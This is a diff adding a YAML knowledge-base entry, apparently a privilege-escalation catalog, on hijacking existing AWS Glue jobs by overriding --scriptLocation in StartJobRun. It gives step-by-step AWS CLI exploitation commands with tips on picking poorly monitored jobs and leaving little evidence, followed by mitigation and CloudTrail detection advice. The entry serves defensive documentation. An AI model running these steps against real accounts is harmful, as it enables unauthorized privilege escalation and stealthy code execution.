@@ -1,0 +1,160 @@
+id: glue-008
+name: glue:StartJobRun
+category: existing-passrole
+services:
+  - glue
+
+permissions:
+  required:
+    - permission: glue:StartJobRun
+      resourceConstraints: Must be able to start an existing Glue job whose execution role has the desired permissions
+  additional:
+    - permission: glue:ListJobs
+      resourceConstraints: Useful for discovering existing Glue jobs
+    - permission: glue:GetJob
+      resourceConstraints: Useful for identifying the job's execution role, script mode, and NonOverridableArguments
+    - permission: glue:GetJobRun
+      resourceConstraints: Useful for monitoring the started job run
+    - permission: glue:GetJobRuns
+      resourceConstraints: Useful for reviewing prior job runs and normal execution patterns
+    - permission: s3:PutObject
+      resourceConstraints: Required only when staging the replacement script or library in a bucket the job role can read; not needed if a suitable object already exists
+    - permission: logs:DescribeLogStreams
+      resourceConstraints: Useful for locating the job run's CloudWatch log stream
+    - permission: logs:GetLogEvents
+      resourceConstraints: Useful for reading the replacement script's output from the job run logs
+    - permission: iam:GetRole
+      resourceConstraints: Useful for reviewing the execution role's permissions before selecting a target job
+    - permission: iam:ListRoles
+      resourceConstraints: Useful for discovering privileged execution roles available to existing Glue jobs
+
+description: A principal with `glue:StartJobRun` can start an existing AWS Glue job with run-level arguments that replace the job's script for that run. The `--scriptLocation` job argument overrides the script configured in the job's command, and `--extra-py-files` can add attacker-controlled Python libraries. The started run executes under the job's existing execution role, so the caller needs no `iam:PassRole` and does not need to modify the job definition. This lets the caller execute arbitrary code with the privileges of any role attached to a Glue job they can start. The access obtained is limited to the permissions of those job roles, but may include administrative access or sensitive data access. This is stealthier than `glue:UpdateJob` or `glue:CreateJob` because the job definition remains unchanged and the override is visible only in the `StartJobRun` request and subsequent job-run activity.
+
+prerequisites:
+  admin:
+    - An existing Glue job must be startable by the principal
+    - The job's execution role must have administrative permissions (e.g., AdministratorAccess or an equivalent custom policy)
+    - The principal must be able to place a script or Python library in an S3 location the job role can read, or such an object must already exist
+    - The job must not pin the relevant script or library arguments in NonOverridableArguments
+  lateral:
+    - An existing Glue job must be startable by the principal
+    - The job's execution role permissions determine the level of access gained
+    - The principal must be able to place a script or Python library in an S3 location the job role can read, or such an object must already exist
+    - The job must not pin the relevant script or library arguments in NonOverridableArguments
+
+limitations: |
+  This path provides access only through roles already attached to Glue jobs that the principal can start. It does not allow passing an arbitrary role the job is not already using. If the available job roles have limited permissions, the access gained is limited to those permissions, though it may still enable multi-hop attacks or access to sensitive data.
+
+  The replacement script or library must be readable by the job's execution role, and the relevant arguments must not be protected by the job's `NonOverridableArguments` setting. A successful `StartJobRun` response only confirms that Glue accepted the run; confirm code execution through the job state and CloudWatch logs. The `--extra-py-files` variant depends on the original script importing a module that can be shadowed, whereas `--scriptLocation` directly replaces the job's entrypoint script.
+
+exploitationSteps:
+  awscli:
+    - step: 1
+      command: |
+        aws glue list-jobs --region us-east-1
+      description: Discover existing Glue jobs. Prefer jobs the principal can start whose execution roles have useful permissions, especially jobs that run infrequently or are not closely monitored.
+    - step: 2
+      command: |
+        aws glue get-job \
+          --region us-east-1 \
+          --job-name TARGET_JOB \
+          --query 'Job.{Role:Role,ScriptLocation:Command.ScriptLocation,NonOverridableArguments:NonOverridableArguments,DefaultArguments:DefaultArguments}'
+      description: Retrieve the job's execution role and script configuration. Check that the desired `--scriptLocation` or `--extra-py-files` argument is not pinned in NonOverridableArguments.
+    - step: 3
+      command: |
+        cat > /tmp/glue_probe.py <<'PY'
+        import boto3
+
+        sts = boto3.client("sts")
+        print(sts.get_caller_identity())
+        PY
+
+        aws s3 cp /tmp/glue_probe.py s3://STAGING_BUCKET/glue_probe.py
+      description: Upload a replacement script to an S3 bucket the job's execution role can read. The example prints the caller identity to confirm the job role; a real payload could instead access data or modify IAM permissions allowed by that role.
+    - step: 4
+      command: |
+        RUN_ID=$(aws glue start-job-run \
+          --region us-east-1 \
+          --job-name TARGET_JOB \
+          --arguments='--scriptLocation="s3://STAGING_BUCKET/glue_probe.py"' \
+          --query 'JobRunId' \
+          --output text)
+
+        echo "$RUN_ID"
+      description: Start the existing job with the replacement script. No `iam:PassRole` is required because Glue uses the role already attached to the job. The job definition itself is not changed.
+    - step: 5
+      command: |
+        aws glue get-job-run \
+          --region us-east-1 \
+          --job-name TARGET_JOB \
+          --run-id "$RUN_ID" \
+          --query 'JobRun.{State:JobRunState,ErrorMessage:ErrorMessage,LogGroupName:LogGroupName}'
+      description: Monitor the run until it succeeds or fails. A successful state indicates Glue ran the job; use the logs to confirm the replacement script executed under the job role.
+    - step: 6
+      command: |
+        aws logs describe-log-streams \
+          --region us-east-1 \
+          --log-group-name LOG_GROUP_NAME \
+          --log-stream-name-prefix "$RUN_ID" \
+          --query 'logStreams[].logStreamName'
+      description: Locate the log stream for the job run. The log group name is returned by `get-job-run`; the output from the replacement script should be visible in these logs.
+    - step: 7
+      command: |
+        aws glue get-job \
+          --region us-east-1 \
+          --job-name TARGET_JOB \
+          --query 'Job.Command.ScriptLocation'
+      description: Confirm that the job definition still points to its original script. The override applies only to the started run, which reduces the evidence left in the job configuration.
+
+recommendation: |
+  Treat `glue:StartJobRun` as a code-execution permission for every role attached to a Glue job.
+
+  - **Pin code and library locations** - Set `--scriptLocation` and any library arguments such as `--extra-py-files` in the job's `NonOverridableArguments` so run-level arguments cannot replace them. Example configuration:
+
+  ```json
+  {
+    "--scriptLocation": "s3://trusted-glue-assets/approved-script.py"
+  }
+  ```
+
+  - **Restrict who can start jobs** - Grant `glue:StartJobRun` only to principals that need it and scope it to specific job ARNs:
+
+  ```json
+  {
+    "Effect": "Allow",
+    "Action": "glue:StartJobRun",
+    "Resource": "arn:aws:glue:REGION:ACCOUNT_ID:job/ApprovedJob"
+  }
+  ```
+
+  - **Keep execution roles least-privileged** - Do not attach administrative policies to Glue job roles that do not need them. Review every job role that trusts `glue.amazonaws.com`.
+  - **Protect script buckets** - Restrict write access to buckets that Glue job roles read, and monitor unexpected object uploads to paths used by Glue jobs.
+  - **Monitor CloudTrail** - Alert on `StartJobRun` requests that include `--scriptLocation` or `--extra-py-files`, especially when the caller does not normally start that job or the script location differs from the job's configured location.
+  - **Correlate execution** - Follow a suspicious `StartJobRun` by checking for the job execution role creating a CloudWatch log stream and making API calls under its own identity.
+  - **Audit job arguments** - Periodically review Glue jobs for missing `NonOverridableArguments` and for execution roles with excessive permissions.
+
+discoveryAttribution:
+  firstDocumented:
+    author: Gowtham Muthusamy
+    organization: Exaforce
+    date: 2026
+    link: https://www.exaforce.com/threat-intelligence/aws-glue-startjobrun-scriptlocation-hijack
+  derivativeOf:
+    pathId: glue-005
+    modification: "Overrides the script through StartJobRun run arguments instead of updating the job, removing the iam:PassRole and glue:UpdateJob prerequisites"
+
+references:
+  - title: "Exaforce - AWS Glue Privilege Escalation Without iam:PassRole"
+    url: https://www.exaforce.com/threat-intelligence/aws-glue-startjobrun-scriptlocation-hijack
+  - title: "AWS Glue - StartJobRun API"
+    url: https://docs.aws.amazon.com/glue/latest/webapi/API_StartJobRun.html
+  - title: "AWS Glue - Job parameters"
+    url: https://docs.aws.amazon.com/glue/latest/dg/aws-glue-programming-etl-glue-arguments.html
+  - title: "AWS Service Authorization Reference - AWS Glue"
+    url: https://docs.aws.amazon.com/service-authorization/latest/reference/list_awsglue.html
+
+relatedPaths:
+  - glue-002
+  - glue-003
+  - glue-005
+  - glue-007
